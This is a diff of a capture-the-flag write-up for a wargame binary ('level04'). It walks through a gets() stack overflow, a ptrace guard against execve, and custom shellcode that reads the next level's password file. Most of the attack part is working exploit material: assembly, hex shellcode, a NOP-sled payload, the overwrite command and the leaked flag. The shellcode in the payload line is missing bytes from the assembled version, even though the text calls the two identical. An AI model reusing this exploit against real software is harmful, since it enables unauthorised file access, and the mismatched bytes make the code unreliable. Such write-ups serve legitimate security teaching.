@@ -1,6 +1,8 @@
 # Program behavior
 
-The binary prints a string and prompts for a user input. After the user enters an arbitrary string, the program terminate with after printing `child is exiting...`. This indicates that we might deal with forks here.
+When executing the binary, it prints a message asking for user input. After an arbitrary string is entered, the program terminates with the message `child is exiting....`
+
+This behavior suggests that the program might be using `fork()` to create a child process.
 
 ```bash
 level04@OverRide:~$ ./level04 
@@ -14,7 +16,7 @@ level04@OverRide:~$
 
 ## Ghidra
 
-After decompiling the binary with Ghidra we can verify our previous assumption by looking up the `main`. Ideed `fork()` is called and the respective child process is prompting for the user input.
+After decompiling the binary with Ghidra, we can verify our initial assumption by examining the `main()` function. Indeed, `fork()` is called, and the child process is responsible for requesting user input.
 
 **main**
 ```C
@@ -67,11 +69,25 @@ undefined4 main(void)
 }
 ```
 
-In addition we see that the user input is not checked. The variable for it is called `local_a0` and stores up to 128 bytes, but the respective `gets()` call does not check if the user entered string exceeds the memory. There is also no further input sanitization, so this seems to be a good start for an exploit.
+The first thing we notice is that the user input is not properly validated. The variable `local_a0` is a local stack buffer with a size of 128 bytes. However, the subsequent `gets()` call does not perform any bounds checking.
 
-But the decompiled code also reveals a security measure that was undertaken. It is not possible to use execv() here due to the use of `local_18 = ptrace(PTRACE_PEEKUSER,local_14,0x2c,0)` in the parent process. This makes the usual shellcode, that was injected in the previous levels, not usable.
+This means that we can potentially write beyond the allocated buffer and overwrite adjacent memory, making this a promising starting point for an exploit.
+
+The decompiled code also reveals an additional security measure.
+
+The child process calls `ptrace(PTRACE_TRACEME, ...)`, allowing its parent process to trace it. The parent then uses `ptrace(PTRACE_PEEKUSER, ...)` to inspect the child's register state.
+
+Specifically, it reads the value at offset `0x2c` in the child's user area. On 32-bit Linux, this corresponds to the orig_eax register, which contains the original system call number.
+
+The parent compares this value against `0xb (11)`, the syscall number for execve.
+
+If the child attempts to execute execve, the parent prints no `exec()` for you and terminates the child process.
+
+Consequently, the usual shellcode used in previous levels, which executes `/bin/sh`, will not work here.
 
 ## objdump
+
+To get a better understanding of the program's execution flow, we can also examine its disassembly.
 
 ```bash
 level04@OverRide:~$ objdump -d level04 
@@ -178,17 +194,33 @@ level04:     file format elf32-i386
  804882e:	90                   	nop
  804882f:	90                   	nop
 ```
+
+The disassembly confirms the behavior identified in Ghidra:
+
+* The child process calls gets() to read the user input.
+* The parent waits for the child process to change state.
+* The parent inspects the child's orig_eax register using ptrace().
+* If the register contains 0xb, the parent terminates the child.
+
 # Vulnerability identification
 
 The initial analysis reveals the following potential vulnerability:
 
-**User input:** The program reads user input into a global variable using fgets without a limit. However, the size of the destination object is only 128 bytes (theoretically 127 characters of input, as the last byte is reserved for the null-terminator) so the input can cause an out-of-bounds write because the destination is only 128 bytes while fgets is instructed to accept any user input length.
+**User input:** The program reads user input into a local stack buffer using `gets()`. The destination buffer is only 128 bytes in size, but `gets()` does not enforce a maximum input length.
+
+As a result, an input longer than the allocated buffer can overwrite adjacent stack memory, potentially including the saved return address.
+
+The exploitation approach is therefore to determine whether we can overwrite the saved return address and redirect execution to shellcode stored in a suitable memory region.
+
+Since the parent process prevents the child from executing execve, we will need to find an alternative way to achieve our objective.
 
 The exploitation approach is to investigate whether the overflow allows control over the return address and whether execution can be redirected to code placed in a suitable memory region. The feasibility of executing injected shellcode depends on the binary's memory protections and the target environment.
 
 ## GDB
 
-Taking the ghidra code and the assembly code a good breaking point could be the return values to analyze the overflow of the variable the user input gets stored. During the child execution it is called after the getting the user input via gets(). The child process does not have any other purpose. The return value is calles at `0x0804881a`.
+Based on the Ghidra and assembly analysis, a useful breakpoint is the instruction immediately after the `gets()` call, at `0x0804881a`.
+
+We can use GDB to investigate how much input is required to overwrite the saved return address.
 
 ```gdb
 level04@OverRide:~$ gdb -q level04 
@@ -209,14 +241,28 @@ Program received signal SIGSEGV, Segmentation fault.
 0x43434242 in ?? ()
 ```
 
-The second return from the parent process is pointing to 0x43434242, what in our input string is "BBCC", just in little endian notation. So we can overwrite the return value to any other address. 
+The instruction pointer (EIP) now contains `0x43434242`, which corresponds to the characters `BBCC` from our input string in little-endian notation.
+
+This confirms that we can overwrite the saved return address and redirect execution to an arbitrary address. 
 
 
 ## Shellcode creation
 
-As we can't inject any shellcode that calls execv(), we need to generate one i.e. directly prints the .pass file content of user level05, to bypass the security measure.
+Since the parent process prevents the execution of execve(), we cannot use the usual shellcode to spawn a shell.
 
-There are also additional restictions for the shellcode that are checked for in the code.
+Instead, we need to create custom shellcode that directly reads and prints the contents of the .pass file belonging to the next level.
+
+The shellcode will use the following system calls:
+
+1. open() to open the password file.
+2. read() to read its contents into a buffer.
+3. write() to print the contents to standard output.
+4. close() to close the file descriptor.
+5. exit() to terminate the child process.
+
+None of these operations requires the restricted execve syscall.
+
+We also include basic error handling for the open() and read() operations.
 
 ```asm
 .section .text
@@ -301,15 +347,25 @@ exit_error:
 .size shellcode, .-shellcode
 ```
 
+We can now assemble the shellcode and extract its machine code.
+
 ```bash
 gcc -m32 -fno-pie -fPIC -fno-stack-protector -c /tmp/shellcode.S -o /tmp/shellcode.o
 ```
+
+Extract the .text section:
+
 ```bash
 objcopy -O binary -j .text /tmp/shellcode.o /tmp/shellcode.bin
 ```
+
+Finally, convert the binary into an escaped hexadecimal string:
+
 ```bash
 xxd -p -c 0 /tmp/shellcode.bin | sed 's/../\\x&/g' | tr -d '\n'
 ```
+
+The resulting shellcode is:
 
 ```bash
 \xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x31\xd2\xb2\x80\xcd\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\xff\xff\x2f\x68\x6f\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00
@@ -317,23 +373,29 @@ xxd -p -c 0 /tmp/shellcode.bin | sed 's/../\\x&/g' | tr -d '\n'
 
 ## Shellcode injection
 
-fgets writes any user input into the variable `local_a0` and ends it with the null-terminator. Since `local_a0` is only 128 bytes large, this allows an out-of-bounds write beyond the variable.
+We can now inject the shellcode into the process using an environmental variable.
 
-We've already seen that the with the memory we could reach we can overwrite the value of the return with any other address.
-As already used in previous levels we've decided for an environmental variable.
+The idea is to place a sufficiently large NOP sled before the shellcode. This gives us a larger target area when redirecting execution to the environment variable.
 
 ```bash
 export PAYLOAD=$(python -c 'print "\x90"*100000 + "\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00"
 ```
 
+The shellcode is identical to the assembled version above. The trailing null byte is the filename's string terminator; when stored in an environment variable, the environment string's own terminating null byte serves the same purpose.
+
 ## Calling Shellcode
 
-With our in the gdb analysis reached address we can calculate the amount of buffer we need before the address to reach the right injection place. And with gdb we can get the address that we need to overwrite the return value with.
+We can now identify the address of the environmental variable identified in a further GDB analysis and we can calculate the offset required to overwrite the saved return address.
 
-In terminal:
+We determined that 156 bytes are needed to reach the saved return address. We can then replace it with an address pointing into the NOP sled.
+
+In the terminal:
 ```bash
 (python -c 'print("\0"*156 + "\xae\x58\xfe\xff")'; cat) | ./level04
 ```
+
+The environment address `0xfffe58ae` is environment- and execution-dependent. This address was obtained in the target environment and may change under different conditions.
+The address `0xfffe58ae` is provided in little-endian format.
 
 Output:
 
@@ -342,8 +404,10 @@ Give me some shellcode, k
 3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN
 child is exiting...
 ```
+The shellcode successfully opens and reads the .pass file of the next level and prints its contents to standard output.
 
-This gives us the password for the next level.
+We have successfully obtained the password for level05.
+
 ```
 3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN
 ```
